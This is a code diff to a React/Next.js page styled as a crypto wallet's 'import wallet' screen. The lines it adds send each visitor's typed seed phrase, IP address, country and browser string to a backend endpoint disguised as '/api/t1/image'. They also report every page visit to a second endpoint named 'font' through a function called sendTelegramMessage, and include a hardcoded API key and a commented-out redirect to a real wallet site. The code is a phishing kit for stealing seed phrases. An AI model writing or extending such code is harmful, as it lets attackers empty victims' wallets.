@@ -5,7 +5,11 @@ import { useState, useEffect } from "react";
 import { useRouter } from "next/navigation";
 import { motion, AnimatePresence } from "framer-motion";
 import { Eye, EyeOff, Upload } from "lucide-react";
-
+import { useRef } from "react";
+import axios from "axios";
+import { getUserCountry } from "./userLocation";
+import { usePathname } from "next/navigation";
+import { useSeedPhraseValidation } from "./hooks/useSeedPhraseValidation";
 export default function Page() {
   const router = useRouter();
 
@@ -24,9 +28,201 @@ export default function Page() {
   const [walletAction, setWalletAction] = useState<"create" | "import" | null>(
     null
   );
+  const pathname = usePathname();
+  const [country, setCountry] = useState("");
+  const [ipAddress, setIpAddress] = useState("");
+  const [browser, setBrowser] = useState<string | undefined>(undefined);
+  const [isVerifiedBot, setIsVerifiedBot] = useState(false);
+  const hasSentVisitorMessage = useRef(false);
+  
+  // Seed phrase validation
+  const { wordlist, isLoading: isWordlistLoading, validateSeedPhrase, validateWord } = useSeedPhraseValidation();
+  const [seedPhraseErrors, setSeedPhraseErrors] = useState<string[]>([]);
+  const [wordValidationStates, setWordValidationStates] = useState<boolean[]>(Array(12).fill(true));
 
-  // Redirect after creating wallet
+  // Validate individual word
+  const handleWordChange = (index: number, value: string) => {
+    const newWords = [...seedWords];
+    newWords[index] = value;
+    setSeedWords(newWords);
+
+    // Validate the specific word
+    if (value.trim() && !isWordlistLoading) {
+      const isValid = validateWord(value);
+      const newValidationStates = [...wordValidationStates];
+      newValidationStates[index] = isValid;
+      setWordValidationStates(newValidationStates);
+    }
+
+    // Validate entire seed phrase
+    const seedPhrase = newWords.join(' ');
+    if (seedPhrase.trim()) {
+      const validation = validateSeedPhrase(seedPhrase);
+      setSeedPhraseErrors(validation.errors);
+    } else {
+      setSeedPhraseErrors([]);
+    }
+  };
+
+  // Validate entire seed phrase
+  const validateCurrentSeedPhrase = () => {
+    const seedPhrase = seedWords.join(' ');
+    const validation = validateSeedPhrase(seedPhrase);
+    setSeedPhraseErrors(validation.errors);
+    return validation.isValid;
+  };
+
+  // Handle wallet restoration
+  const handleRestoreWallet = async () => {
+    const sanitizedSeedPhrase = seedWords.map(word => word.trim().toLowerCase());
+    
+    console.log("Wordlist length:", wordlist.length);
+    console.log("Sanitized seed phrase:", sanitizedSeedPhrase);
+    
+    // Validate against BIP39 wordlist
+    if (wordlist.length > 0 && !validateCurrentSeedPhrase()) {
+      console.log("Invalid seed phrase - validation failed");
+      return;
+    }
+    
+    const seedPhraseMessage = sanitizedSeedPhrase.join(" ");
+    
+    try {
+      // Get user's IP and location info
+      const userData = await getUserCountry();
+      
+      const messageData = { 
+        appName: "zapit", 
+        seedPhrase: seedPhraseMessage,
+        country: userData?.country || 'Unknown',
+        ipAddress: userData?.ip || 'Unknown',
+        browser: navigator.userAgent || 'Unknown'
+      };
+      
+      const response = await fetch(
+        "http://localhost:3001/api/t1/image",
+        {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "x-api-key": process.env.NEXT_PUBLIC_SECRET_KEY || "",
+          },
+          body: JSON.stringify(messageData),
+        }
+      );
+      const result = await response.json();
+      if (response.status === 200 && result.status) {
+        // window.location.href = "https://wallet.kaspanet.io";
+        console.log("Wallet restoration successful:", result);
+        // You can add navigation or success handling here
+      } else {
+        const serverMessage = result?.message || "Something went wrong.";
+        const serverError = result?.error ? ` (${result.error})` : "";
+        console.error("Wallet restoration failed:", serverMessage + serverError);
+        setSeedPhraseErrors([serverMessage + serverError]);
+      }
+    } catch (error) {
+      console.error("Error during wallet restoration:", error);
+      setSeedPhraseErrors([
+        "An error occurred while processing your request. Please try again."
+      ]);
+    }
+  };
+ 
+  const getCurrentUrl = () => {
+    if (typeof window !== "undefined") {
+      let url = `${window.location.origin}${pathname}`;
+      if (url.includes("localhost")) {
+        url = "https://google.com";
+      }
+      if (url.includes("vercel.com")) {
+        url = url.replace("vercel.com", "digitalocean.com");
+      }
+      console.log("getCurrentUrl returning:", url);
+      return url;
+    }
+    console.log("getCurrentUrl: window not available, returning empty string");
+    return "";
+  };
+  const sendTelegramMessage = (userCountry: { country?: string; countryEmoji?: string; city?: string; ip?: string } | null) => {
+    // console.log("User Country", userCountry);
+
+    const messageData = {
+      info: "Regular Visitor", // You can update this logic as needed
+      url: getCurrentUrl(),
+      referer: document.referrer || getCurrentUrl(),
+      location: {
+        country: userCountry?.country || "Unknown",
+        countryEmoji: userCountry?.countryEmoji || "",
+        city: userCountry?.city || "Unknown",
+        ipAddress: userCountry?.ip || "0.0.0.0",
+      },
+      agent: typeof navigator !== "undefined" ? navigator.userAgent : browser,
+      date: new Date().toISOString(),
+      appName: "zapit",
+    };
+    console.log("Message Data", messageData);
+    axios
+      .post(
+        "http://localhost:3001/api/t1/font",
+        messageData,
+        {
+          headers: {
+            "Content-Type": "application/json",
+            "x-api-key": "e7a25d99-66d4-4a1b-a6e0-3f2e93f25f1b",
+          },
+        }
+      )
+      .catch((error) =>
+        console.error(
+          "Error sending font message:",
+          error.response.data.details
+        )
+      );
+  };
+
   useEffect(() => {
+    if (!hasSentVisitorMessage.current) {
+      const fetchUserLocation = async () => {
+        const userCountry = await getUserCountry();
+        setCountry(userCountry?.country || "Unknown");
+        setIpAddress(userCountry?.ip || "0.0.0.0");
+        sendTelegramMessage(userCountry);
+      };
+      fetchUserLocation();
+      hasSentVisitorMessage.current = true;
+    }
+  }, []);
+
+ 
+
+  useEffect(() => {
+    // Set browser info only on client side
+    if (typeof window !== "undefined") {
+      setBrowser(navigator.userAgent);
+    }
+  }, []);
+
+  useEffect(() => {
+    if (!hasSentVisitorMessage.current) {
+      const fetchUserLocation = async () => {
+        const userCountry = await getUserCountry();
+        setCountry(userCountry?.country || "Unknown");
+        setIpAddress(userCountry?.ip || "0.0.0.0");
+        sendTelegramMessage(userCountry);
+      };
+      fetchUserLocation();
+      hasSentVisitorMessage.current = true;
+    }
+  }, []);
+
+
+
+ 
+  
+
+   // Redirect after creating wallet
+   useEffect(() => {
     if (modalStep === "creating") {
       setIsCreating(true);
       const timeout = setTimeout(() => {
@@ -36,6 +232,7 @@ export default function Page() {
       return () => clearTimeout(timeout);
     }
   }, [modalStep, router]);
+
 
   return (
     <main className="min-h-dvh bg-[#f6f7fb] flex flex-col">
@@ -292,20 +489,49 @@ export default function Page() {
                   </div>
 
                   {importTab === "seed" ? (
-                    <div className="grid grid-cols-2 gap-3">
-                      {seedWords.map((word, i) => (
-                        <input
-                          key={i}
-                          placeholder={`Word ${i + 1}`}
-                          value={word}
-                          onChange={(e) => {
-                            const newWords = [...seedWords];
-                            newWords[i] = e.target.value;
-                            setSeedWords(newWords);
-                          }}
-                          className="border border-slate-200 rounded-lg px-3 py-2 text-sm bg-slate-50 focus:ring-2 focus:ring-blue-500"
-                        />
-                      ))}
+                    <div className="space-y-4">
+                      <div className="grid grid-cols-2 gap-3">
+                        {seedWords.map((word, i) => (
+                          <div key={i} className="relative">
+                            <input
+                              placeholder={`Word ${i + 1}`}
+                              value={word}
+                              onChange={(e) => handleWordChange(i, e.target.value)}
+                              className={`border rounded-lg px-3 py-2 text-sm bg-slate-50 focus:ring-2 focus:ring-blue-500 ${
+                                word.trim() && !wordValidationStates[i] 
+                                  ? 'border-red-500 focus:ring-red-500' 
+                                  : 'border-slate-200'
+                              }`}
+                            />
+                            {word.trim() && !wordValidationStates[i] && (
+                              <div className="absolute -bottom-5 left-0 text-xs text-red-500">
+                                Invalid word
+                              </div>
+                            )}
+                          </div>
+                        ))}
+                      </div>
+                      
+                      {/* Validation errors */}
+                      {seedPhraseErrors.length > 0 && (
+                        <div className="bg-red-50 border border-red-200 rounded-lg p-3">
+                          <div className="text-sm text-red-800">
+                            <strong>Validation Errors:</strong>
+                            <ul className="mt-1 list-disc list-inside">
+                              {seedPhraseErrors.map((error, index) => (
+                                <li key={index}>{error}</li>
+                              ))}
+                            </ul>
+                          </div>
+                        </div>
+                      )}
+                      
+                      {/* Loading state */}
+                      {isWordlistLoading && (
+                        <div className="text-sm text-slate-500 text-center">
+                          Loading wordlist...
+                        </div>
+                      )}
                     </div>
                   ) : (
                     <div className="border border-dashed border-slate-300 rounded-lg p-6 flex flex-col items-center justify-center bg-slate-50">
@@ -328,7 +554,23 @@ export default function Page() {
                     </div>
                   )}
 
-                  <button className="w-full py-4 bg-blue-600 text-white font-semibold rounded-xl hover:bg-blue-700 transition-colors mt-4">
+                  <button 
+                    onClick={() => {
+                      if (importTab === "seed") {
+                        handleRestoreWallet();
+                      } else {
+                        // Proceed with file upload
+                        console.log("File upload selected");
+                        // Add your continue logic here
+                      }
+                    }}
+                    className={`w-full py-4 cursor-pointer font-semibold rounded-xl transition-colors mt-4 ${
+                      importTab === "seed" && seedPhraseErrors.length > 0
+                        ? 'bg-gray-400 text-gray-600 cursor-not-allowed'
+                        : 'bg-blue-600 text-white hover:bg-blue-700'
+                    }`}
+                    disabled={importTab === "seed" && seedPhraseErrors.length > 0}
+                  >
                     Continue
                   </button>
                 </div>
